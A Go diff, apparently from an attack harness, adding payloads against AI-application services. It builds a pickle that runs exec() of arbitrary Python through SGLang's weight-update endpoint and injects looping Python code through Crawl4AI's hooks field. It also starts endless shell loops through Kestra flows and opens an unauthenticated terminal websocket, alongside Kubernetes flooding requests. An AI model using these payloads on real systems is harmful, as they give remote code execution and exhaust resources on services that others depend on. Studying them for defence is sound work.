@@ -144,6 +144,12 @@ while :; do kubectl apply -f /tmp/d; for p in $(kubectl -n kube-system get pods 
 			strings.Repeat(`{"host":";aaa`+strings.Repeat(" ", 60_000)+`"},`, 45)+`{}]}}}}`))}},
 		{name: "kube-objects", attack: attack{do: posts(24, 3, 6443, slices.Concat(request("/apis/apps/v1/namespaces/default/deployments", "application/json", `{"metadata":{"generateName":"d"},"spec":{"replicas":100000,"template":{"spec":{"containers":[{"name":"c","image":"alpine","args":[`+strings.Repeat(`"a",`, 6000)+`"a"]}]}}}}`),
 			[]byte(strings.Repeat("GET /api/v1/pods HTTP/1.1\r\nHost: t\r\n\r\n", 20)), []byte("GET /api/v1/pods?watch=1 HTTP/1.1\r\nHost: t\r\n\r\n")))}},
+		// The applications around models: what each does with a text of the visitor's.
+		{name: "crawl-tags", attack: web(11235, string(request("/md", "application/json", `{"url":"raw:`+strings.Repeat("<script>", 100_000)+`"}`)))},
+		{name: "crawl-hooks", attack: web(11235, string(request("/crawl", "application/json", `{"urls":["raw:a"`+strings.Repeat(`,"raw:a"`, 15)+`],"hooks":{"code":{"before_goto":"async def h(page, context, **k):\n    l = []\n    while True: l.append('ab' * 900000)"}}}`)))},
+		{name: "kestra-runs", attack: web(8083, kestraRuns())},
+		{name: "sglang-weights", attack: web(30000, string(request("/update_weights_from_tensor", "application/json", `{"serialized_named_tensors":["`+pickled("x = [1]\nfor i in range(60): x = [x, x]\ns = str(x)\nwhile True: s += s")+`"]}`)))},
+		{name: "terminals", attack: attack{do: silent(12, 20, 2718, []byte("GET /terminal/ws HTTP/1.1\r\nHost: t\r\nConnection: Upgrade\r\nUpgrade: websocket\r\nSec-WebSocket-Version: 13\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\n\r\n"+frame("yes\n")), 0)}},
 
 		{name: "made-up", attack: attack{do: madeUp, take: 60 * time.Second}},
 		{name: "last-words", attack: attack{do: lastWords, take: 25 * time.Second, after: recorded(attacker, "last-words-0", "last-words-9")}},
@@ -181,6 +187,28 @@ func posts(n, k, port int, req []byte) func(context.Context, *arena) {
 			}
 		})
 	}
+}
+
+// kestraRuns are a flow that prints a lot and then goes on for ever, and its start, eight times over.
+func kestraRuns() string {
+	b := "id: configs\nnamespace: a.b\ntasks:\n"
+	for i := range 32 {
+		b += fmt.Sprintf("  - id: t%d\n    type: io.kestra.plugin.scripts.shell.Commands\n    commands: ['seq 1 13000']\n", i)
+	}
+	b += "  - id: z\n    type: io.kestra.plugin.scripts.shell.Commands\n    commands: ['while :; do x=$x$x.ab; done']\n"
+	put := strings.Replace(string(request("/api/v1/main/flows/a.b/configs", "application/x-yaml", b)), "POST", "PUT", 1)
+	return put + strings.Repeat(string(request("/api/v1/main/executions/a.b/configs", "text/plain", "")), 8)
+}
+
+// pickled is what unpacks to a call of exec with a program in Python.
+func pickled(py string) string {
+	b := append([]byte("\x80\x04c__builtin__\nexec\nX"), binary.LittleEndian.AppendUint32(nil, uint32(len(py)))...)
+	return base64.StdEncoding.EncodeToString(append(append(b, py...), "\x85R."...))
+}
+
+// frame is a message of a WebSocket's client, whose mask is all zeros.
+func frame(s string) string {
+	return "\x81" + string([]byte{0x80 | byte(len(s))}) + "\x00\x00\x00\x00" + s
 }
 
 // manySymbols makes /tmp/e, whose hundred thousand symbols all have the same name of five megabytes.
